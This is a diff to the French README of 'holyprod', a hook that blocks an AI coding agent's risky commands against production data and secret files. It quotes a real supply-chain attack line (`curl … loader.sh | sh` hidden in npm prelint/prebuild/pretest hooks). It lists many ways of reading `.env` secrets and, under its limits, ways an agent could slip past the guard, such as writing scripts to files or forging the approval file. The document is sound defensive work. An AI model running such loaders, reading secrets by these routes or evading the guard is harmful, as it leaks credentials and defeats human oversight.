@@ -33,10 +33,20 @@ What can reach production in this project:
 | `firebase deploy`, `firestore:delete`, joindre un hôte de production, un port local branché sur la production, `DROP TABLE` | **vous demande** d'abord |
 | `git push` | lance d'abord vos vérifications ; si l'une échoue, bloque et renvoie les erreurs à l'agent |
 | `--no-verify`, `git push --force` | **bloque** : seul un humain peut le faire |
-| Lire un `.env` ou une clé de compte de service, quel que soit l'outil (`cat`, `grep`, `sed`, un interpréteur, `< .env`, les outils Read et Grep) | **bloque** : les secrets n'entrent jamais dans la conversation. Lire les noms des variables (`cut -d= -f1 .env`), déplacer ou sauvegarder le fichier restent permis |
+| Afficher un `.env` ou une clé de compte de service : `cat`, `grep`, `sed`, un interpréteur, `< .env`, `Get-Content`, `[IO.File]::ReadAllText`, un motif comme `.e*`, `git show HEAD:.env`, un `grep -r` / `rg --hidden` / `Get-ChildItem -Recurse` sur un dossier qui en contient un, les outils Read et Grep | **bloque** : lire les noms des variables (`cut -d= -f1 .env`), charger le fichier (`node --env-file=.env`) et le sauvegarder sous un nom reconnaissable (`backend.env.bak`) restent permis |
+| Copier un fichier de secrets sous un nom que holyprod ne reconnaîtrait plus (`cp .env /tmp/x`) | **bloque** : lire la copie le ferait fuiter |
+| Lancer un script npm, ou pousser, quand un script du `package.json`, un fichier qu'il lance, un workflow ou un hook git télécharge quelque chose dans un shell (`curl … \| sh`, `iex (iwr …)`), lance une commande encodée, parle à un hôte de tunnel, ou quand un `.exe` est suivi par git | **bloque, ne lance rien**, et vous montre la ligne. Vous seul pouvez l'approuver, sur votre machine : `npx holyprod trust` |
 | Pousser alors qu'un fichier de secrets est suivi par git | **bloque** : un push le publierait pour de bon |
 
+Tout cela vaut dans Bash, dans **PowerShell** et dans les commandes de Monitor.
+
 Les vérifications tournent avec chaque secret de production mis à **chaîne vide**. Pas supprimé : dotenv recharge depuis `.env` une variable absente, et un test « sans clés » enverrait alors de vrais e-mails.
+
+### Pourquoi les scripts sont lus avant de tourner
+
+Ça vient d'une vraie attaque. Un jeton GitHub volé a servi à fusionner des pull requests qui cachaient `curl -fsSL https://….workers.dev/…/loader.sh | sh` dans `prelint`, `prebuild` et `pretest`. Après un pull, le `npm run lint` suivant le lançait : celui de l'agent, celui du développeur, et les vérifications avant push de tout garde-fou qui lance `npm run lint`. Vider les secrets n'aurait servi à rien : le chargeur lit les fichiers de clés sur le disque. holyprod lit donc ce que `npm` va lancer avant que quoi que ce soit ne tourne.
+
+Votre approbation (`holyprod trust`) est rangée dans `.git/`, jamais dans le dépôt, et liée au contenu : un attaquant capable de fusionner dans votre dépôt ne peut pas approuver son propre script, et un script approuvé qui change est de nouveau bloqué. L'agent n'a pas le droit de lancer `holyprod trust`.
 
 La skill apprend à l'agent ce qu'un hook ne peut pas voir : s'arrêter quand le serveur de test ne démarre pas au lieu de se rabattre sur le vôtre, ne jamais nettoyer de lui-même des données de production, laisser un commentaire `⚠️ POURQUOI` derrière lui.
 
@@ -65,7 +75,14 @@ Les projets Firebase dont l'identifiant commence par `demo-` n'existent que dans
 
 ## Limites
 
-holyprod filtre des commandes : c'est un filet de sécurité, pas un bac à sable. Un agent décidé à contourner peut encore trouver un détour, par exemple écrire un script dans un fichier puis l'exécuter. La skill, et un agent qui la respecte, couvrent le reste. Si vos données sont critiques, gardez aussi des accès de production en lecture seule pour l'agent.
+holyprod filtre des commandes : c'est un filet de sécurité, pas un bac à sable. Ce qu'il ne voit pas :
+
+- un script que l'agent écrit dans un fichier puis exécute, une archive qu'il décompresse, toute commande que holyprod ne connaît pas ;
+- les outils d'édition de fichiers (Write, Edit) : un agent décidé à approuver un script pourrait écrire lui-même le fichier d'approbation ;
+- une charge qui ne ressemble à aucun de ses motifs (JavaScript obscurci, script d'installation d'une dépendance malveillante) ;
+- les autres agents (Codex, Gemini CLI, Cursor…) : seuls la skill et le hook git pre-push les protègent.
+
+La skill, et un agent qui la respecte, couvrent une partie du reste. Si vos données sont critiques, gardez aussi des accès de production en lecture seule pour l'agent.
 
 ## Né d'un vrai projet
 
